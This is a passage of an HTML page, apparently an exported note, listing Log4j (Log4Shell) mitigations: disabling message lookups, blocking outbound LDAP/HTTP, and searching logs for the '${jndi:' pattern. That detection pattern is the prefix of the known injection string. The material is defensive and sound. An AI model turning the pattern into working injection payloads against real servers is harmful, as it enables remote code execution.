id="{&lt;hl" class="">Use <code>-Dlog4j2.formatMsgNoLookups=true</code></td></tr><tr id="22b79f40-5bcf-8027-9479-cf5e0b2ca116"><td id="mJy~" class="">🌐 Egress Controls</td><td id="{&lt;hl" class="">Block LDAP/HTTP outbound from application hosts</td></tr><tr id="22b79f40-5bcf-80b7-bd53-c90451b1fd7a"><td id="mJy~" class="">🔍 Logging Review</td><td id="{&lt;hl" class="">Check logs for <code>${jndi:</code> or similar patterns</td></tr></tbody></table></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
